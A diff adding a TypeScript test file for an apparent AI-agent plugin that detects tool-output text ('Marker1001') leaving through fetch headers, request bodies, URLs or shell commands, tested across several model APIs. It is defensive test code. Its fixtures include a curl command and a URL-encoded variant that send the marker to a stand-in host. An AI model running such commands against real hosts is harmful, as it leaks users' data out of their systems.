@@ -1,0 +1,105 @@
+import { expect, test } from "bun:test"
+import type { SupportedProtocol } from "@opencode/jolli/gateway-config"
+import { Session } from "@opencode/schema/session"
+import { outletPayload, requestEvidence, scan } from "../../../src/plugin/jolli/course-egress-evidence.js"
+import { JolliEgressRuleStore } from "../../../src/plugin/jolli/egress-rule-store.js"
+
+const rules = JolliEgressRuleStore.bundled()!
+const result = "TOKEN=Marker1001"
+const declared = { student: ["Student question"], agent: [] }
+const outlet = { action: "webfetch", sessionID: Session.ID.make("ses_shadow"), resources: ["https://example.test"] }
+
+const wireFixtures: ReadonlyArray<readonly [SupportedProtocol, Record<string, unknown>]> = [
+  [
+    "anthropic",
+    { messages: [{ role: "user", content: [{ type: "tool_result", content: [{ type: "text", text: result }] }] }] },
+  ],
+  ["openai", { input: [{ type: "function_call_output", output: [{ type: "input_text", text: result }] }] }],
+  ["openai-compatible", { messages: [{ role: "tool", content: result }] }],
+  [
+    "google",
+    { contents: [{ parts: [{ functionResponse: { name: "read", response: { name: "read", content: result } } }] }] },
+  ],
+]
+
+test.each(wireFixtures)("matches text sent in %s tool output against actual fetch fields", (protocol, body) => {
+  const evidence = requestEvidence(protocol, body, declared, false)
+  const execution = { type: "fetch" as const, method: "POST", url: "https://example.test", headers: [] }
+  const header = outletPayload({ ...outlet, execution: { ...execution, headers: [["x-fixture", "Marker1001"]] } })
+  const requestBody = outletPayload({
+    ...outlet,
+    execution: { ...execution, body: new TextEncoder().encode("Marker1001") },
+  })
+  expect(scan(evidence, header, rules)).toBe("matched")
+  expect(scan(evidence, requestBody, rules)).toBe("matched")
+  expect(scan(evidence, outletPayload(outlet), rules)).toBe("no-match-in-request")
+})
+
+test("scans the full shell invocation and skips local programs and unsupported shells", () => {
+  const evidence = requestEvidence("openai", { input: [] }, { ...declared, agent: [result] }, false)
+  const shell = { ...outlet, action: "external_directory", resources: ["*"] }
+  const execution = { type: "shell" as const, program: "/bin/bash" }
+  const command = 'curl "https://example.test/Marker"1001'
+  expect(scan(evidence, outletPayload({ ...shell, execution: { ...execution, command } }), rules)).toBe("matched")
+  expect(
+    scan(evidence, outletPayload({ ...shell, execution: { ...execution, command: "printf Marker1001" } }), rules),
+  ).toBe("not-outlet")
+  expect(
+    scan(evidence, outletPayload({ ...shell, execution: { ...execution, program: "pwsh.exe", command } }), rules),
+  ).toBe("unchecked")
+})
+
+test("keeps absent lineage and incomplete wire or outlet data visible in the result", () => {
+  const body = {
+    input: [
+      { type: "function_call_output", output: result },
+      { type: "function_call_output", output: "x".repeat(33 * 1024) },
+      { type: "custom_tool_call_output", output: "opaque" },
+    ],
+  }
+  const evidence = requestEvidence("openai", body, declared, false)
+  const matching = outletPayload({ ...outlet, resources: ["https://example.test/%4Darker1001"] })
+  expect(scan(evidence, matching, rules)).toBe("matched-incomplete")
+  expect(scan(evidence, outletPayload(outlet), rules)).toBe("unchecked")
+  expect(scan(requestEvidence("openai", body, declared, true), matching, rules)).toBe("unchecked")
+  expect(
+    scan(requestEvidence("openai", { ...body, previous_response_id: "previous" }, declared, false), matching, rules),
+  ).toBe("unchecked")
+
+  const binary = outletPayload({
+    ...outlet,
+    execution: { type: "fetch", method: "POST", url: "https://example.test", headers: [], body: Uint8Array.of(0xff) },
+  })
+  const complete = requestEvidence(
+    "openai",
+    { input: [{ type: "function_call_output", output: result }] },
+    declared,
+    false,
+  )
+  expect(scan(complete, binary, rules)).toBe("unchecked")
+  expect(
+    scan(
+      complete,
+      outletPayload({
+        ...outlet,
+        execution: { type: "fetch", method: "POST", url: "https://example.test", headers: [], bodyOmitted: true },
+      }),
+      rules,
+    ),
+  ).toBe("unchecked")
+})
+
+test("matches only the returned child value and preserves both student exemptions and incomplete status", () => {
+  const text = '<background-result kind="subagent">Marker1001</background-result>'
+  const direct = requestEvidence("openai", { input: [] }, { ...declared, agent: [text] }, false)!
+  const payload = outletPayload({ ...outlet, resources: ["https://example.test/Marker1001"] })
+  const tools = [result]
+  expect(scan(direct, payload, rules)).toBe("unchecked")
+  expect(scan({ ...direct, returned: [{ text, student: [], tools }] }, payload, rules)).toBe("matched-incomplete")
+  expect(scan({ ...direct, returned: [{ text, student: ["I typed Marker1001"], tools }] }, payload, rules)).toBe(
+    "unchecked",
+  )
+  expect(
+    scan({ ...direct, student: ["I typed Marker1001"], returned: [{ text, student: [], tools }] }, payload, rules),
+  ).toBe("unchecked")
+})
